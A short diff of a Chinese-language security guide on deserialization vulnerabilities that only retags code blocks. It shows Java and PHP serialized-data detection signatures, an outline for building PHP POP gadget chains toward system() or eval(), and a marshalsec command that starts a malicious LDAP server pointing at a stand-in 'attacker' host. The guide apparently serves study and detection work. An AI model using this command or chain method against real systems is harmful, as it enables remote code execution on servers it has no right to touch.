@@ -16,7 +16,7 @@
 
 **检测标识**
 
-```
+```text
 二进制流: AC ED 00 05 (hex头部)
 Base64:   rO0AB (编码后头部)
 常见位置: Cookie、ViewState、JMX、RMI、T3协议、HTTP Body
@@ -58,7 +58,7 @@ java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer "http://attacker/#Exploit"
 
 **检测标识**
 
-```
+```text
 格式: O:4:"User":2:{s:4:"name";s:5:"admin";s:3:"age";i:25;}
 关键函数: unserialize(), phar://协议触发
 ```
@@ -74,7 +74,7 @@ java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer "http://attacker/#Exploit"
 
 **POP链构造思路**
 
-```
+```text
 1. 找入口: __wakeup()/__destruct() 中调用$this->xxx属性的方法
 2. 跳板: 通过__toString()/__call()/__get() 链接到其他类
 3. 终点: 到达system()/eval()/file_put_contents()等危险函数
